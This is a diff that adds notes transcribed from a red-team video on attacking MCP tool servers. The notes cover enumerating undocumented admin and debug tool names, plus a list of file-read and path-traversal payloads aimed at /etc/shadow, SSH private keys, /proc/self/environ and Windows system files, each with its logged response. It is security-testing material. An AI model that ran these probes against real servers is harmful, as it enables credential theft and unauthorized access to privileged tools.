@@ -1,0 +1,37 @@
+# 来源：4.MCP/03. Attacking tools The execute vector.mp4
+# 时间段：t=1374-1632s（test_security_through_obscurity / test_unknown_tool_enumeration）
+# 置信度：高（[MCP] 日志画面清晰）
+# 依据：原始帧画面逐字符核对
+
+## Attack Category: Access Control / Security Through Obscurity（画面原文）
+What We're Testing 摘要：Many developers implement security by obscurity, by simply not advertising certain tools in the tools/list response.
+Technique（画面原文要点）：
+1 Create persistent MCP client session
+2 Initialize session
+3 Define list of potential sensitive tool names (admin, debug, internal, system, config, etc.)
+4 Attempt to call each candidate tool name directly via tools/call
+5 Analyze responses:
+   - 'Unknown tool' → good defense
+   - Success → CRITICAL vulnerability!
+6 Check if undocumented tools perform privileged actions
+
+## 枚举的候选工具名及响应（"Unknown tool: <name>"，isError:true）
+admin_debug, admin_reset, admin_panel, admin_exec, admin_shell, admin_login,
+admin_override, admin_access, admin_mode, debug_shell, debug_info, debug_echo, debug_mode
+
+## 文件读取载荷（对读取类工具的路径探测，响应为 Export failed ...）
+/etc/passwd                      -> [Errno 13] Permission denied: '/etc/passwd'
+/etc/shadow                      -> [Errno 13] Permission denied: '/etc/shadow'
+/root/.ssh/id_rsa                -> [Errno 13] Permission denied: '/root/.ssh/id_rsa'
+/proc/self/environ               -> [Errno 13] Permission denied: '/proc/self/environ'
+../../../../etc/passwd           -> [Errno 2] No such file or directory: '../../../../etc/passwd'
+../../etc/shadow                 -> [Errno 2] No such file or directory: '../../etc/shadow'
+C:/Windows/win.ini               -> [Errno 2] No such file or directory: 'C:/Windows/win.ini'
+C:\Windows\System32\drivers\etc\hosts -> Successfully exported logs to C:\Windows\System32\drivers\etc\hosts （isError:false）
+
+## 其它响应样例
+Backup failed: name 'shutil' is not defined   （服务端代码缺陷暴露，重复出现多次）
+PASSED
+
+## Red-Team Assessment 要点（画面文字）
+- Attackers Tried: Reviewed tool definitions... identifying hidden functionality or backend processing paths by injecting unexpected or privileged parameters...
